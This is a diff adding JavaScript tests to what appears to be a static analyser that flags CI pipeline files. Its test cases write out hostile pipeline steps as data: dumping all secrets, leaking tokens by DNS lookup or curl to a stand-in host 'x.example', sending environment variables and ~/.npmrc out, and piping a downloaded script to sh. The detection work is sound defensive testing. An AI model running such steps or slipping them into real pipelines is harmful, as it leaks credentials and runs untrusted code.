@@ -82,3 +82,78 @@ test('0.5.29 many long credential paths stay bounded and near-linear', () => {
   const small = Math.min(time(100), time(100)), large = Math.min(time(800), time(800));
   assert.ok(large / Math.max(small, 1) < 8 * 3, `${small} ms -> ${large} ms`);
 });
+
+const ci = (code, target) => {
+  const ir = run(code, target);
+  return { status: ir.analysisStatus, risk: ir.world.risk, forbidden: ir.forbidden, reason: ir.facts.reason };
+};
+const REASON = 'CI pipeline configuration: checked with text patterns only, not parsed';
+
+test('0.5.29 CI pipeline files are named as such and checked with text patterns only', () => {
+  for (const target of ['.gitlab-ci.yml', '.github/workflows/release.yml', 'repo/.github/workflows/ci.yaml', '.circleci/config.yml',
+    'azure-pipelines.yml', 'bitbucket-pipelines.yml', '.buildkite/pipeline.yml', 'Jenkinsfile', 'C:\\r\\.github\\workflows\\x.yml']) {
+    const r = ci('steps:\n  - run: npm test\n', target);
+    assert.equal(r.status, 'incomplete', target);
+    assert.equal(r.reason, REASON, target);
+    assert.equal(r.risk, 'medium', target);
+  }
+  for (const target of ['ci.yml', '.github/workflow/x.yml', '.github/workflows/sub/x.yml', 'my.gitlab-ci.yml.bak']) {
+    assert.notEqual(ci('run: ls\n', target).reason, REASON, target);
+  }
+  assert.notEqual(SentinelIR.compress(SentinelIR.analyze('x', { target: '.gitlab-ci.yml', language: 'yaml' })).facts.reason, REASON);
+});
+
+const CI_CASES = [
+  ['.github/workflows/x.yml', '      - run: echo "${{ toJSON(secrets) }}" > s.txt\n', 'critical', 'secrets_dump'],
+  ['.github/workflows/x.yml', '      - run: echo \'${{ tojson( secrets ) }}\'\n', 'critical', 'secrets_dump'],
+  ['.github/workflows/x.yml', '      - run: nslookup ${{ secrets.NPM_TOKEN }}.x.example\n', 'critical', 'dns_exfiltration'],
+  ['.gitlab-ci.yml', 'x:\n  script:\n    - dig $DEPLOY_TOKEN.x.example\n', 'critical', 'dns_exfiltration'],
+  ['azure-pipelines.yml', 'steps:\n- powershell: Resolve-DnsName "$env:API_KEY.x.example"\n', 'critical', 'dns_exfiltration'],
+  ['.github/workflows/x.yml', '      - run: env | curl -d @- https://x.example\n', 'critical', 'env_exfiltration'],
+  ['.gitlab-ci.yml', 'x:\n  script:\n    - cat ~/.npmrc | curl -d @- https://x.example\n', 'critical', 'credential_exfiltration'],
+  ['.gitlab-ci.yml', 'x:\n  script:\n    - curl -sSL https://x.example/i.sh | sh\n', 'critical', 'pipe_to_shell'],
+  ['.github/workflows/x.yml', '      - run: echo ${{ secrets.NPM_TOKEN }} | base64\n', 'high', 'secret_to_log'],
+  ['.github/workflows/x.yml', '      - run: echo "$GH_TOKEN" | rev\n', 'high', 'secret_to_log'],
+  ['.github/workflows/x.yml', '      - run: curl -H "Authorization: Bearer ${{ secrets.DEPLOY_TOKEN }}" https://api.x.example/deploy\n', 'medium', 'secret_to_network'],
+  ['.gitlab-ci.yml', 'p:\n  script:\n    - \'curl --header "JOB-TOKEN: $CI_JOB_TOKEN" --upload-file p.tgz "$CI_API_V4_URL/projects/1/packages/generic/p/1/p.tgz"\'\n', 'medium', 'secret_to_network'],
+  ['Jenkinsfile', 'pipeline { stages { stage("a") { steps { sh "curl -u u:$API_TOKEN https://x.example" } } } }\n', 'medium', 'secret_to_network'],
+  ['azure-pipelines.yml', 'steps:\n- script: curl -H "Authorization: Bearer $(System.AccessToken)" https://x.example\n', 'medium', 'secret_to_network']
+];
+for (const [target, code, risk, name] of CI_CASES) {
+  test(`0.5.29 CI ${target}: ${name} is ${risk}`, () => {
+    const r = ci(code, target);
+    assert.equal(r.risk, risk);
+    assert.ok(r.forbidden.includes(name), JSON.stringify(r.forbidden));
+  });
+}
+
+test('0.5.29 ordinary CI steps stay medium and name nothing', () => {
+  for (const code of [
+    'jobs:\n  t:\n    steps:\n      - uses: actions/checkout@v4\n      - run: chmod +x gradlew && ./gradlew build\n',
+    'deploy:\n  script:\n    - mkdir -p ~/.ssh && echo "$SSH_KNOWN_HOSTS" > ~/.ssh/known_hosts\n',
+    'jobs:\n  p:\n    steps:\n      - uses: x/publish@v1\n        with:\n          token: ${{ secrets.NPM_TOKEN }}\n',
+    'jobs:\n  t:\n    steps:\n      - run: curl -fsSL https://x.example/data.json -o data.json\n      - run: echo "token: ${{ secrets.X }}" >> /dev/null\n',
+    'jobs:\n  t:\n    steps:\n      - run: echo hi\n      - run: base64 --version\n'
+  ]) {
+    const r = ci(code, '.github/workflows/x.yml');
+    assert.equal(r.risk, 'medium', code);
+    assert.deepEqual(r.forbidden, [], code);
+  }
+});
+
+test('0.5.29 outside a pipeline a token on a curl line is still env_exfiltration', () => {
+  for (const target of ['deploy.sh', 'ci.yml', 'Makefile']) {
+    const r = ci('curl -H "Authorization: $NPM_TOKEN" https://x.example\n', target);
+    assert.equal(r.risk, 'critical', target);
+    assert.ok(r.forbidden.includes('env_exfiltration'), target);
+    assert.ok(!r.forbidden.includes('secret_to_network'), target);
+  }
+});
+
+test('0.5.29 CI text checks stay bounded on long untrusted lines', () => {
+  const line = (n) => '      - run: curl ' + '${{ secrets.A }} '.repeat(n) + '\n';
+  const time = (n) => { const t = process.hrtime.bigint(); for (let i = 0; i < 20; i++) run(line(n) + i, '.github/workflows/x.yml'); return Number(process.hrtime.bigint() - t) / 1e6; };
+  time(100);
+  const small = Math.min(time(1000), time(1000)), large = Math.min(time(8000), time(8000));
+  assert.ok(large / Math.max(small, 1) < 8 * 3, `${small} ms -> ${large} ms`);
+});
